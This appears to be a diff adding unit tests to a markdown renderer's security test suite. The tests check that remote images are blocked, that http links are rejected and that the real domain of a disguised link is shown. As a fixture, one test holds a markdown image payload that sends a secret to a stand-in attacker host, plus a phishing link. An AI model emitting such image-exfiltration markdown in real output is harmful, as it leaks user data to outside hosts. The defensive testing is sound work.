@@ -28,4 +28,42 @@ describe('SafeMarkdown (Wave 7 — zero raw HTML injection)', () => {
     expect(html).not.toContain('<script>');
     expect(html).toContain('&lt;script&gt;');
   });
+
+  it('blocks remote markdown images, rejects http: links, and shows real domain on disguised https links', () => {
+    const html = renderToStaticMarkup(
+      createElement(SafeMarkdown, {
+        content: [
+          '![exfil](https://evil.example.com/pixel.png?leak=secret)',
+          '[Join Zoom](https://phish.example.net/steal)',
+          '[Insecure](http://example.com/insecure)',
+        ].join('\n'),
+      }),
+    );
+    expect(html).not.toContain('<img');
+    expect(html).toContain('[Image blocked: exfil]');
+    expect(html).toContain('phish.example.net');
+    expect(html).not.toContain('href="http://example.com/insecure"');
+  });
+
+  it('renders fenced code blocks, blockquotes, and tables safely', () => {
+    const html = renderToStaticMarkup(
+      createElement(SafeMarkdown, {
+        content: [
+          '> Note: Outlook timed out',
+          '',
+          '| Source | Status |',
+          '| --- | --- |',
+          '| Gmail | Ready |',
+          '',
+          '```ts',
+          'const x = 1;',
+          '```',
+        ].join('\n'),
+      }),
+    );
+    expect(html).toContain('<blockquote');
+    expect(html).toContain('<table');
+    expect(html).toContain('<pre');
+    expect(html).toContain('const x = 1;');
+  });
 });
